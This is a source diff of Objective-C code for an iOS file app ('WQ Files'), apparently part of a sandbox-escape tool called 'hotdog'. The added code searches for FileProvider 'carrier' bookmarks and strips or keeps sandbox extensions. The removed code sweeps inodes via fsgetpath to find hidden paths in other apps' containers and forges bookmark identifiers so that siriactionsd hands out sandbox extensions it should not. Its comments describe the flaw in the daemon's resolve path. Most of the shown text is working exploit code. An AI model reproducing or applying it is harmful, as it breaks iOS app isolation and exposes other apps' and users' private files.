+            v = OSSwapHostToLittleInt32([kv[0] unsignedIntValue]); [body appendBytes:&v length:4];
+            v = OSSwapHostToLittleInt32([kv[1] unsignedIntValue]); [body appendBytes:&v length:4];
+            v = 0; [body appendBytes:&v length:4];
+        }
+    }
+    for (NSUInteger i = 0; i + 1 < tocOffsets.count; i++) {
+        uint32_t nextOff = OSSwapHostToLittleInt32([tocOffsets[i + 1] unsignedIntValue]);
+        [body replaceBytesInRange:NSMakeRange([tocOffsets[i] unsignedIntValue] + 12, 4) withBytes:&nextOff length:4];
+    }
+    uint32_t firstTOC = OSSwapHostToLittleInt32([tocOffsets[0] unsignedIntValue]);
+    [body replaceBytesInRange:NSMakeRange(0, 4) withBytes:&firstTOC length:4];
+    NSMutableData *out = [NSMutableData dataWithBytes:src.bytes length:hdr];
+    [out appendData:body];
+    uint32_t total = OSSwapHostToLittleInt32((uint32_t)out.length);
+    [out replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
+    return out;
 }
 
-#pragma mark - fsgetpath
+// What the daemon is sent: folder requests without extensions
+// (WQHotdogKeepExtensions=1 keeps them, for tests); iOS 16.4.1, 17.3.1 and
+// 18.5 leak every one they get. The startup probe (a bookmark of our tmp)
+// keeps its own on every version: on 17.3.1 siriactionsd reads through it
+// and refuses without ("deny(1) file-read-data .../tmp", EPERM), and an
+// EPERM here must only ever mean a stuck service. One per launch.
+static __attribute__((unused)) NSData *wq_hd_outgoing_bookmark(NSData *bm, BOOL probe)
+{
+    static BOOL keep;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        keep = [NSUserDefaults.standardUserDefaults boolForKey:@"WQHotdogKeepExtensions"];
+    });
+    if (keep || probe) return bm;
+    NSData *stripped = wq_bm_without_extensions(bm);
+    static dispatch_once_t logged;
+    if (stripped.length != bm.length)
+        dispatch_once(&logged, ^{ wq_log(@"hotdog: sending bookmarks without their sandbox extension (%lu -> %lu bytes), so siriactionsd has none to leak", (unsigned long)bm.length, (unsigned long)stripped.length); });
+    return stripped;
+}
 
-#include <sys/syscall.h>
-#include <sys/mount.h>
+#pragma mark - the carrier bookmark
 
-#ifndef SYS_fsgetpath
-#define SYS_fsgetpath 557
+// A real FileProvider bookmark supplies the opaque prefix the daemon expects.
+// The vulnerable resolve path does not recheck it against the replacement
+// provider/domain/item, so a bookmark from LocalStorage ("On My iPhone") is
+// just as usable as one from CloudDocs.
+static NSString *const kWQHotdogCarrierPref = @"WQHotdogCarrierBookmark.v1";
+
+// The blob is base64 and may itself contain "/", so split at the provider
+// ("/com.") instead of taking the second "/"-separated component.
+static BOOL wq_hd_parse_fp_blob(NSString *fpid, NSString **outBlob)
+{
+    if (![fpid isKindOfClass:NSString.class] || ![fpid hasPrefix:@"fp:/"]) return NO;
+    NSRange provider = [fpid rangeOfString:@"/com." options:0 range:NSMakeRange(4, fpid.length - 4)];
+    if (provider.location != NSNotFound && provider.location > 4) {
+        NSString *blob = [fpid substringWithRange:NSMakeRange(4, provider.location - 4)];
+        if (blob.length) { if (outBlob) *outBlob = blob; return YES; }
+    }
+    NSArray<NSString *> *parts = [fpid componentsSeparatedByString:@"/"];
+    if (parts.count >= 4 && [parts[1] length]) {
+        if (outBlob) *outBlob = parts[1];
+        return YES;
+    }
+    return NO;
+}
+
+// Validate and split a bookmark's FileProvider identifier (key 0x2070).
+static BOOL wq_hd_carrier_from_bookmark(NSData *b, NSData **outBM, NSString **outBlob)
+{
+    if (!b.length) return NO;
+    NSData *rec = wq_bm_record(b, 0x2070);
+    NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+    NSString *blob = nil;
+    if (!wq_hd_parse_fp_blob(fpid, &blob)) return NO;
+    if (outBM) *outBM = b;
+    if (outBlob) *outBlob = blob;
+    return YES;
+}
+
+static BOOL wq_hd_bookmark_for(NSString *path, NSData **outBM, NSError **outError)
+{
+    NSError *e = nil;
+    NSData *bm = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
+                                        includingResourceValuesForKeys:nil
+                                                         relativeToURL:nil
+                                                                 error:&e];
+    if (outBM) *outBM = bm;
+    if (outError) *outError = e;
+    return bm.length > 0;
+}
+
+// Bookmark a URL and lift the opaque blob from its FileProvider identifier.
+// `label` names the source in the Log without exposing the blob itself.
+static BOOL wq_hd_carrier_from_url(NSURL *url, NSString *label, NSData **outBM, NSString **outBlob)
+{
+    BOOL scoped = [url startAccessingSecurityScopedResource];
+    NSData *b = nil;
+    NSError *e = nil;
+    BOOL made = wq_hd_bookmark_for(url.path, &b, &e);
+    if (scoped) [url stopAccessingSecurityScopedResource];
+    if (!made) {
+        wq_log(@"hotdog: carrier %@: bookmark failed (%@ %ld)", label, e.domain, (long)e.code);
+        return NO;
+    }
+    if (!wq_hd_carrier_from_bookmark(b, outBM, outBlob)) {
+        wq_log(@"hotdog: carrier %@: bookmark has no FileProvider identifier", label);
+        return NO;
+    }
+    wq_log(@"hotdog: carrier from %@", label);
+    return YES;
+}
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outURL, NSData **outScope,
+                                   NSTimeInterval timeout, NSString **outError);
+
+// Try one candidate path as a carrier.
+static BOOL wq_hd_carrier_from(NSString *path, NSData **outBM, NSString **outBlob)
+{
+    struct stat st;
+    if (lstat(path.fileSystemRepresentation, &st) != 0) {
+        wq_log(@"hotdog: carrier %@: not present (errno %d)", path.lastPathComponent, errno);
+        return NO;
+    }
+    return wq_hd_carrier_from_url([NSURL fileURLWithPath:path], path.lastPathComponent, outBM, outBlob);
+}
+
+// Scan a folder for any real FileProvider bookmark (the folder itself or one
+// of up to 16 children, depth-first). Used for "Mobile Documents" providers
+// and for a shared "File Provider Storage" folder.
+static BOOL wq_hd_scan_carrier_dir(NSString *dir, NSUInteger depth, NSData **outBM, NSString **outBlob)
+{
+    NSData *b = nil;
+    if (wq_hd_bookmark_for(dir, &b, NULL) && wq_hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
+    if (depth == 0) return NO;
+    NSArray<NSString *> *entries = [NSFileManager.defaultManager contentsOfDirectoryAtPath:dir error:NULL];
+    if (!entries) return NO;
+    NSUInteger checked = 0;
+    for (NSString *entry in [entries sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([entry hasPrefix:@"."]) continue;
+        NSString *child = [dir stringByAppendingPathComponent:entry];
+        if (wq_hd_bookmark_for(child, &b, NULL) && wq_hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
+        if (depth > 1 && wq_hd_scan_carrier_dir(child, depth - 1, outBM, outBlob)) return YES;
+        if (++checked >= 16) break;
+    }
+    return NO;
+}
+
+static NSArray<NSString *> *wq_hd_mobile_document_candidates(void)
+{
+    NSMutableArray *out = [NSMutableArray array];
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    [out addObject:docs];
+    [out addObject:[docs stringByAppendingPathComponent:@"com~apple~CloudDocs"]];
+    NSArray *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL];
+    for (NSString *child in [children sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([child hasPrefix:@"."] || [child isEqualToString:@"com~apple~CloudDocs"]) continue;
+        [out addObject:[docs stringByAppendingPathComponent:child]];
+    }
+    return out;
+}
+
+// A shared "File Provider Storage" folder is the on-disk half of an "On My
+// iPhone" provider. The AppGroup parent is normally denied; when a grant from
+// worse_query is around (iOS 26/27), this can still find a carrier without the
+// picker. It is only a convenience: the picker below is the reliable route.
+static BOOL wq_hd_file_provider_storage_carrier(NSData **outBM, NSString **outBlob)
+{
+    NSString *root = @"/private/var/mobile/Containers/Shared/AppGroup";
+    NSArray<NSString *> *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:root error:NULL];
+    for (NSString *child in children) {
+        NSString *storage = [[root stringByAppendingPathComponent:child]
+                             stringByAppendingPathComponent:@"File Provider Storage"];
+        struct stat st;
+        if (lstat(storage.fileSystemRepresentation, &st) != 0 || !S_ISDIR(st.st_mode)) continue;
+        if (wq_hd_scan_carrier_dir(storage, 2, outBM, outBlob)) {
+            wq_log(@"hotdog: carrier from File Provider Storage (%@)", child);
+            return YES;
+        }
+    }
+    return NO;
+}
+
+// The first automatic lookup. With iCloud Drive on, its Mobile Documents
+// bookmark is itself a FileProvider bookmark; otherwise resolving it gives
+// temporary access so CloudDocs and the other provider folders can be
+// bookmarked. Every step is logged, so one device run shows what exists.
+static BOOL wq_hd_find_automatic_carrier(NSData **outBM, NSString **outBlob)
+{
+    // WQ Files' own Documents folder is shared in Files (On My iPhone →
+    // WQ Files: UIFileSharingEnabled), so it may belong to the LocalStorage
+    // domain and its bookmark carry a FileProvider identifier. Needs no
+    // access to anything else; logged either way.
+    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    if (ownDocs.length && wq_hd_carrier_from(ownDocs, outBM, outBlob)) {
+        wq_log(@"hotdog: carrier is WQ Files' own Documents folder");
+        return YES;
+    }
+
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    NSData *docsBM = nil;
+    NSError *docsError = nil;
+    if (wq_hd_bookmark_for(docs, &docsBM, &docsError) && docsBM.length) {
+        if (wq_hd_carrier_from_bookmark(docsBM, outBM, outBlob)) {
+            wq_log(@"hotdog: carrier is the Mobile Documents bookmark");
+            return YES;
+        }
+        // Access to the folder first, or a denied parent looks like a missing
+        // CloudDocs directory when its bookmark is made below.
+        NSData *scope = nil;
+        NSString *error = nil;
+        if (wq_hd_resolve_bookmark(docsBM, NULL, &scope, 4.0, &error) && scope.length) {
+            // Held like the other extra extensions, so the oldest are
+            // released: consumed and dropped, each search leaked one.
+            wq_hd_hold_extra(wq_hd_consume_scope(scope), @"Mobile Documents bootstrap");
+            wq_log(@"hotdog: Mobile Documents bootstrap granted");
+        } else {
+            wq_log(@"hotdog: Mobile Documents bootstrap failed (%@)", error ?: @"no token");
+        }
+    } else {
+        wq_log(@"hotdog: Mobile Documents bookmark failed (%@ %ld)", docsError.domain, (long)docsError.code);
+    }
+
+    for (NSString *candidate in wq_hd_mobile_document_candidates()) {
+        if (wq_hd_carrier_from(candidate, outBM, outBlob)) return YES;
+    }
+    if (wq_hd_scan_carrier_dir(docs, 2, outBM, outBlob)) {
+        wq_log(@"hotdog: carrier from a Mobile Documents child");
+        return YES;
+    }
+    if (wq_hd_file_provider_storage_carrier(outBM, outBlob)) return YES;
+    return NO;
+}
+
 #endif
 
-/// fsgetpath(buf, buflen, fsid*, objid) -> length, or -1/errno.
-static long FsGetPath(char *buf, size_t len, fsid_t fsid, uint64_t objid) {
-    return syscall(SYS_fsgetpath, buf, len, &fsid, objid);
-}
-
-#pragma mark - inode sweep as a capability
-
-static NSArray<NSDictionary *> *gSweep = nil;
-
-static NSLock *SweepLock(void) {
-    static NSLock *lock;
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ lock = [NSLock new]; });
-    return lock;
-}
-
-static NSArray<NSDictionary *> *SweepSnapshot(void) {
-    NSLock *lock = SweepLock();
+static void wq_hd_install_carrier(NSData *bm, NSString *blob)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
     [lock lock];
-    NSArray<NSDictionary *> *snapshot = gSweep;
+    gCarrierBM = bm;
+    gCarrierBlob = blob;
+    gHDCarrierSearched = YES;
+    gHDCarrierSearchFailed = NO;
+    [NSUserDefaults.standardUserDefaults setObject:bm forKey:kWQHotdogCarrierPref];
     [lock unlock];
-    return snapshot;
+    wq_hd_clear_failures();
 }
 
-NSDictionary *hd_inode_sweep(unsigned long long maxInodes, double seconds) {
-    struct statfs sfs;
-    if (statfs("/private/var/mobile", &sfs) != 0)
-        return @{ @"tried": @0, @"resolved": @0, @"hidden": @0, @"elapsed": @0,
-                  @"categories": @[], @"paths": @[] };
-    fsid_t fsid = sfs.f_fsid;
-    NSString *ourContainer = [[[NSSearchPathForDirectoriesInDomains(
-        NSDocumentDirectory, NSUserDomainMask, YES) firstObject]
-        stringByDeletingLastPathComponent] copy];
+// Prefer the explicitly chosen/persisted carrier. Only when none exists, try
+// the automatic sources above. Unlike dispatch_once, this cache can be
+// replaced after a successful picker result even when the first lookup failed.
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static BOOL wq_hd_carrier_search(NSData **outBM, NSString **outBlob);
 
-    NSMutableArray<NSDictionary *> *paths = [NSMutableArray array];
-    NSDate *t0 = [NSDate date];
-    unsigned long long tried = 0, resolved = 0, hidden = 0;
-    char buf[PATH_MAX];
-
-    // name -> @[total, hidden, NSMutableArray samples]
-    NSMutableDictionary *cats = [NSMutableDictionary dictionary];
-    void (^bump)(NSString *, BOOL, NSString *) = ^(NSString *cat, BOOL isHidden, NSString *p) {
-        NSMutableArray *c = cats[cat];
-        if (!c) { c = [NSMutableArray arrayWithObjects:@0, @0, [NSMutableArray array], nil]; cats[cat] = c; }
-        c[0] = @([c[0] unsignedLongLongValue] + 1);
-        if (isHidden) {
-            c[1] = @([c[1] unsignedLongLongValue] + 1);
-            NSMutableArray *samples = c[2];
-            if (samples.count < 8) [samples addObject:p];
-        }
-    };
-
-    for (unsigned long long ino = 1; ino <= maxInodes; ino++) {
-        if (-[t0 timeIntervalSinceNow] > seconds) break;
-        tried++;
-        if (FsGetPath(buf, sizeof(buf), fsid, ino) < 0) continue;
-        resolved++;
-        NSString *p = @(buf);
-        if (!p) continue;
-        struct stat st;
-        BOOL accessible = (lstat(p.fileSystemRepresentation, &st) == 0);
-        if (!accessible) hidden++;
-
-        NSString *cat;
-        if (ourContainer.length && [p hasPrefix:ourContainer]) {
-            cat = @"our own container";
-        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/Application/"]) {
-            cat = @"other apps' data containers";
-        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Shared/AppGroup/"]) {
-            cat = @"app groups";
-        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/PluginKitPlugin/"]) {
-            cat = @"app extensions";
-        } else if ([p hasPrefix:@"/private/var/mobile/Library/"]) {
-            cat = @"user Library";
-        } else if ([p hasPrefix:@"/private/var/mobile/Media/"]) {
-            cat = @"user Media";
-        } else {
-            cat = @"other";
-        }
-        bump(cat, !accessible, p);
-
-        [paths addObject:@{ @"ino": @(ino), @"path": p, @"accessible": @(accessible) }];
-    }
-
-    NSMutableArray *catsOut = [NSMutableArray array];
-    for (NSString *k in [cats.allKeys sortedArrayUsingComparator:^NSComparisonResult(NSString *a, NSString *b) {
-        return [cats[b][0] compare:cats[a][0]];
-    }]) {
-        NSArray *c = cats[k];
-        [catsOut addObject:@{ @"name": k, @"total": c[0], @"hidden": c[1], @"samples": c[2] }];
-    }
-
-    double el = -[t0 timeIntervalSinceNow];
-    L(@"inode sweep: %llu tried, %llu resolved, %llu hidden, %.2fs", tried, resolved, hidden, el);
-    for (NSDictionary *c in catsOut)
-        L(@"   %-32s total %@  hidden %@", [c[@"name"] UTF8String], c[@"total"], c[@"hidden"]);
-
-    NSArray<NSDictionary *> *completed = [paths copy];
-    NSLock *lock = SweepLock();
+// One search at a time, and whoever arrives during it waits for its result.
+// Before, a second caller saw "searched a moment ago" and was told there is
+// no carrier while the first was still finding one: at first launch that
+// left the app lists empty.
+static BOOL wq_hd_carrier(NSData **outBM, NSString **outBlob)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
     [lock lock];
-    gSweep = completed;
+    BOOL cached = gCarrierBM.length && gCarrierBlob.length;
+    if (cached) {
+        if (outBM) *outBM = gCarrierBM;
+        if (outBlob) *outBlob = gCarrierBlob;
+    }
     [lock unlock];
-
-    return @{ @"tried": @(tried), @"resolved": @(resolved), @"hidden": @(hidden),
-              @"elapsed": @(el), @"categories": catsOut, @"paths": completed };
-}
-
-/// A carrier bookmark plus the two identifier components we must reuse verbatim: the
-/// prefix (ignored by the daemon but structurally required) and a REAL domain UUID.
-static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain,
-                      NSString **outError) {
-    static NSData *bm; static NSString *blob, *dom;
-    static NSLock *carrierLock;
+    if (cached) return YES;
+    static NSRecursiveLock *searching;   // recursive: a search that asks again gets "searched a moment ago"
     static dispatch_once_t once;
-    dispatch_once(&once, ^{ carrierLock = [NSLock new]; });
-
-    [carrierLock lock];
-    if (!bm) {
-        NSDictionary *c = hd_connect();
-        if (![c[@"ok"] boolValue]) {
-            NSString *why = c[@"error"] ?: c[@"control"] ?: @"XPC connect failed";
-            if (outError) *outError = [NSString stringWithFormat:@"XPC connect failed: %@", why];
-            [carrierLock unlock];
-            return NO;
-        }
-        hd_grant(@"/private/var/mobile/Library/Mobile Documents");
-        NSString *e = nil;
-        NSData *b = BookmarkFor(@"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs", &e);
-        NSData *rec = BMRecordFor(b, 0x2070, NULL);
-        NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
-        NSArray *p = [fpid componentsSeparatedByString:@"/"];
-        if (p.count >= 4) { bm = b; blob = p[1]; dom = p[3]; }
-        if (!bm && outError)
-            *outError = [NSString stringWithFormat:@"no carrier bookmark (%@)", e ?: @"no FileProvider id"];
-    }
-    BOOL ok = bm != nil;
-    if (ok) {
-        if (outBM) *outBM = bm;
-        if (outBlob) *outBlob = blob;
-        if (outDomain) *outDomain = dom;
-    }
-    [carrierLock unlock];
+    dispatch_once(&once, ^{ searching = [NSRecursiveLock new]; });
+    [searching lock];
+    BOOL ok = wq_hd_carrier_search(outBM, outBlob);
+    [searching unlock];
     return ok;
 }
 
-
-static NSDictionary *ProbeProviderDomainTimeout(NSString *prov, NSString *domOverride,
-                                                NSString *item, NSTimeInterval timeout) {
-    NSData *bm; NSString *blob, *dom;
-    NSString *carrierError = nil;
-    if (!FPCarrier(&bm, &blob, &dom, &carrierError))
-        return @{ @"provider": prov, @"state": @"error", @"error": carrierError ?: @"no carrier bookmark" };
-    // nil means "reuse the carrier domain"; an empty string is a real empty
-    // domain and must serialize as `provider//item`. The old length check made
-    // every intended empty-domain probe silently reuse CloudDocs' UUID.
-    if (domOverride != nil) dom = domOverride;
-    NSString *fpid = [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, prov, dom, item];
-    NSString *er = nil;
-    NSData *forged = RebuildWithKey(bm, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding],
-                                    0x0101, NO, &er);
-    if (!forged)
-        return @{ @"provider": prov, @"state": @"error", @"error": er ?: @"rebuild failed" };
-    NSString *u = nil, *err = nil; NSData *sc = nil;
-    if (!ResolveOnceTimeout(forged, &u, &sc, &err, timeout)) {
-        // -2001 no such provider; -2014 invalid provider; -1005 answered without item.
-        // Timeouts and unrelated errors are not evidence that a provider is absent.
-        BOOL registered = [err containsString:@"-1005"];
-        BOOL absent = [err containsString:@"-2001"] || [err containsString:@"-2014"];
-        NSString *state = registered ? @"registered" : absent ? @"absent" : @"error";
-        return @{ @"provider": prov, @"state": state, @"error": err ?: @"?" };
+static BOOL wq_hd_carrier_search(NSData **outBM, NSString **outBlob)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    if (gCarrierBM.length && gCarrierBlob.length) {
+        if (outBM) *outBM = gCarrierBM;
+        if (outBlob) *outBlob = gCarrierBlob;
+        [lock unlock];
+        return YES;
     }
-    ConsumeScope(sc);
-    NSString *real = NormalizedPrivatePath(u);
-    long entries = -1;
-    DIR *d = opendir(real.fileSystemRepresentation);
-    if (d) {
-        entries = 0;
-        struct dirent *e;
-        while ((e = readdir(d))) {
-            if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
-            entries++;
+    CFAbsoluteTime now = CFAbsoluteTimeGetCurrent();
+    if (gHDCarrierSearched && now - gHDLastCarrierAttempt < kWQHDCarrierSearchRetry) {
+        [lock unlock];
+        return NO;
+    }
+    gHDCarrierSearched = YES;
+    gHDLastCarrierAttempt = now;
+    [lock unlock];
+
+    NSData *bm = nil;
+    NSString *blob = nil;
+    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kWQHotdogCarrierPref];
+    if (wq_hd_carrier_from_bookmark(saved, &bm, &blob)) {
+        wq_hd_install_carrier(bm, blob);
+        wq_log(@"hotdog: using saved FileProvider carrier");
+    } else {
+        if (saved) [NSUserDefaults.standardUserDefaults removeObjectForKey:kWQHotdogCarrierPref];
+        if (wq_hd_find_automatic_carrier(&bm, &blob)) {
+            wq_hd_install_carrier(bm, blob);
         }
-        closedir(d);
     }
-    return @{ @"provider": prov, @"state": @"granted", @"path": real, @"url": u ?: @"",
-              @"tokenClass": TokenClass(sc), @"tokenBytes": @(sc.length),
-              @"writable": @(access(real.fileSystemRepresentation, W_OK) == 0),
-              @"entries": @(entries), @"item": item };
+    BOOL ok = bm.length && blob.length;
+    [lock lock];
+    gHDCarrierSearchFailed = !ok;
+    [lock unlock];
+    if (!ok) {
+        NSString *reason = @"没有可用的 FileProvider 载体；请在“文件”App 的“我的 iPhone”里选择一个文件夹（hotd0g Local Setup）";
+        wq_log(@"hotdog: %@", reason);
+        wq_hd_set_status(reason);
+    } else if (outBM && outBlob) {
+        *outBM = bm;
+        *outBlob = blob;
+    }
+    return ok;
 }
 
-static NSDictionary *ProbeProviderDomain(NSString *prov, NSString *domOverride, NSString *item) {
-    return ProbeProviderDomainTimeout(prov, domOverride, item, 8);
+#endif
+
+BOOL wq_hotdog_set_carrier_url(NSURL *url)
+{
+    if (!url.isFileURL) return NO;
+    NSData *bm = nil;
+    NSString *blob = nil;
+    if (!wq_hd_carrier_from_url(url, url.lastPathComponent ?: @"picked item", &bm, &blob)) return NO;
+    wq_hd_install_carrier(bm, blob);
+    wq_log(@"hotdog: local carrier saved (%lu bookmark bytes)", (unsigned long)bm.length);
+    return YES;
 }
 
-#pragma mark - granting by inode, and the whole-volume browser
+static BOOL wq_hd_carrier_validated(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    BOOL ready = gCarrierBM.length && gCarrierBlob.length;
+    [lock unlock];
+    if (ready) return YES;
+    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kWQHotdogCarrierPref];
+    if (wq_hd_carrier_from_bookmark(saved, NULL, NULL)) return YES;
+    // WQ Files' own Documents folder (shared in Files under On My iPhone).
+    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    NSData *ownBM = nil;
+    if (ownDocs.length && wq_hd_bookmark_for(ownDocs, &ownBM, NULL) && wq_hd_carrier_from_bookmark(ownBM, NULL, NULL)) return YES;
+    // A cheap look at the automatic sources: bookmark creation only, no XPC.
+    // With iCloud Drive on, the Mobile Documents bookmark itself, or the
+    // CloudDocs folder inside it, carries a FileProvider identifier even when
+    // listing the folder is denied.
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    NSData *docsBM = nil;
+    if (wq_hd_bookmark_for(docs, &docsBM, NULL) && wq_hd_carrier_from_bookmark(docsBM, NULL, NULL)) return YES;
+    NSData *cloudBM = nil;
+    if (wq_hd_bookmark_for([docs stringByAppendingPathComponent:@"com~apple~CloudDocs"], &cloudBM, NULL) &&
+        wq_hd_carrier_from_bookmark(cloudBM, NULL, NULL)) return YES;
+    return NO;
+}
 
-/// path -> inode, built from the sweep. fsgetpath names paths the sandbox hides, so this
-/// map covers targets we cannot `stat` and therefore cannot bookmark by path at all.
-static NSDictionary<NSString *, NSNumber *> *gInoOf = nil;
+WQHotdogCarrierState wq_hotdog_carrier_state(void)
+{
+    if (wq_hd_carrier_validated()) return WQHotdogCarrierReady;
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    BOOL searchFailed = gHDCarrierSearchFailed;
+    [lock unlock];
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    BOOL entries = !searchFailed && [[NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL] count] > 0;
+    return WQHotdogCarrierStateFrom(NO, searchFailed, entries);
+}
 
-static NSDictionary<NSString *, NSNumber *> *BuildInoMap(void) {
-    // Built exactly once from one completed sweep snapshot. dispatch_once blocks the
-    // second caller until the immutable map is fully published.
+BOOL wq_hotdog_has_carrier(void)
+{
+    return wq_hotdog_carrier_state() == WQHotdogCarrierReady;
+}
+
+void wq_hotdog_reset(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    gHDConnected = NO;
+    gHDServiceRefused = NO;
+    gHDIdentityProblem = nil;
+    gHDLastConnectFailure = 0;
+    gHDLastCarrierAttempt = 0;
+    gCarrierBM = nil;
+    gCarrierBlob = nil;
+    gHDCarrierSearched = NO;
+    gHDCarrierSearchFailed = NO;
+    [gHDFailedPaths removeAllObjects];
+    gHDStatus = @"reset; not probed yet";
+    // A probe running now must not publish into the reset state, and the
+    // live connection is closed rather than left to linger.
+    gHDConnectGeneration++;
+    gHDLastConnectDetail = nil;
+    id old = wq_hd_take_connection();
+    [lock unlock];
+    wq_hd_close_connection(old);
+}
+
+#pragma mark - connection
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+
+typedef struct __SecTask *WQHDTaskRef;
+extern WQHDTaskRef SecTaskCreateFromSelf(CFAllocatorRef allocator);
+extern CFTypeRef SecTaskCopyValueForEntitlement(WQHDTaskRef task, CFStringRef entitlement, CFErrorRef *error);
+
+static BOOL wq_hd_bool_entitlement(CFStringRef key)
+{
+    WQHDTaskRef task = SecTaskCreateFromSelf(kCFAllocatorDefault);
+    if (!task) return NO;
+    CFTypeRef value = SecTaskCopyValueForEntitlement(task, key, NULL);
+    CFRelease(task);
+    if (!value) return NO;
+    BOOL on = (CFGetTypeID(value) == CFBooleanGetTypeID()) && CFBooleanGetValue((CFBooleanRef)value);
+    CFRelease(value);
+    return on;
+}
+
+BOOL wq_hotdog_entitled(void)
+{
+    return wq_hd_bool_entitlement(CFSTR("com.apple.developer.siri")) ||
+           wq_hd_bool_entitlement(CFSTR("get-task-allow"));
+}
+
+extern CFStringRef SecTaskCopySigningIdentifier(WQHDTaskRef task, CFErrorRef *error);
+
+// Whether LaunchServices has a record of WQ Files under this bundle ID, as
+// siriactionsd asks it (+[LSBundleRecord bundleRecordWithBundleIdentifier:
+// allowPlaceholder:error:]): 1 yes, 0 no, -1 couldn't ask. WQ Files' sandbox
+// refuses lookups by ID, even its own (-10814, -54 on iPadOS 27.0.1), so it
+// asks for the current process's record and compares the ID.
+static int wq_hd_ls_record_exists(NSString *bundleID)
+{
+    Class bundleRecord = NSClassFromString(@"LSBundleRecord");
+    SEL current = NSSelectorFromString(@"bundleRecordForCurrentProcess");
+    if ([bundleRecord respondsToSelector:current]) {
+        id record = ((id (*)(id, SEL))objc_msgSend)(bundleRecord, current);
+        if (!record) return 0;
+        SEL identifier = NSSelectorFromString(@"bundleIdentifier");
+        if (![record respondsToSelector:identifier]) return -1;
+        NSString *recorded = ((id (*)(id, SEL))objc_msgSend)(record, identifier);
+        return [recorded isKindOfClass:NSString.class] && [recorded isEqualToString:bundleID] ? 1 : 0;
+    }
+    // iOS 15/16 may not have it: the older proxy answers for its own app.
+    Class proxyClass = NSClassFromString(@"LSApplicationProxy");
+    SEL forIdentifier = NSSelectorFromString(@"applicationProxyForIdentifier:");
+    SEL installed = NSSelectorFromString(@"isInstalled");
+    if ([proxyClass respondsToSelector:forIdentifier]) {
+        id proxy = ((id (*)(id, SEL, NSString *))objc_msgSend)(proxyClass, forIdentifier, bundleID);
+        if (![proxy respondsToSelector:installed]) return -1;
+        return ((BOOL (*)(id, SEL))objc_msgSend)(proxy, installed) ? 1 : 0;
+    }
+    return -1;
+}
+
+// siriactionsd only lets a third-party app connect when LaunchServices has a
+// record under the bundle ID in its signature (WQSiriClientBundleID); a
+// private com.apple.shortcuts.* entitlement is the only other way in, and
+// com.apple.developer.siri isn't one. So a signer that writes another ID (or
+// a wildcard) into application-identifier than the one the app is installed
+// under, or an app iOS hasn't registered yet, gets the connection cut off:
+// XPC interrupted, then 4097. Logs what the service sees and returns the
+// reason for the user, or nil when the signature fits.
+static inline BOOL WQSiriIDLooksLikeSignulous(NSString *bundleID)
+{
+    if (!bundleID.length) return NO;
+    NSRegularExpression *pattern = [NSRegularExpression regularExpressionWithPattern:@"^app\\.[a-z]+[0-9]+\\.[a-z]+[0-9]+$" options:0 error:nil];
+    return [pattern firstMatchInString:bundleID options:0 range:NSMakeRange(0, bundleID.length)] != nil;
+}
+
+static NSString *WQSiriClientBundleID(NSString *applicationIdentifier, NSString *signingIdentifier)
+{
+    if (applicationIdentifier.length) {
+        NSRange dot = [applicationIdentifier rangeOfString:@"."];
+        if (dot.location == NSNotFound) return applicationIdentifier;
+        NSString *bundle = [applicationIdentifier substringFromIndex:NSMaxRange(dot)];
+        return bundle.length ? bundle : nil;
+    }
+    return signingIdentifier.length ? signingIdentifier : nil;
+}
+
+static NSString *wq_hd_identity_check(void)
+{
+    NSString *appID = nil, *signing = nil;
+    WQHDTaskRef task = SecTaskCreateFromSelf(kCFAllocatorDefault);
+    if (task) {
+        CFTypeRef value = SecTaskCopyValueForEntitlement(task, CFSTR("application-identifier"), NULL);
+        if (value && CFGetTypeID(value) == CFStringGetTypeID()) appID = CFBridgingRelease(value);
+        else if (value) CFRelease(value);
+        CFStringRef identifier = SecTaskCopySigningIdentifier(task, NULL);
+        if (identifier) signing = CFBridgingRelease(identifier);
+        CFRelease(task);
+    }
+    NSString *seen = WQSiriClientBundleID(appID, signing);
+    NSString *installed = NSBundle.mainBundle.bundleIdentifier ?: @"";
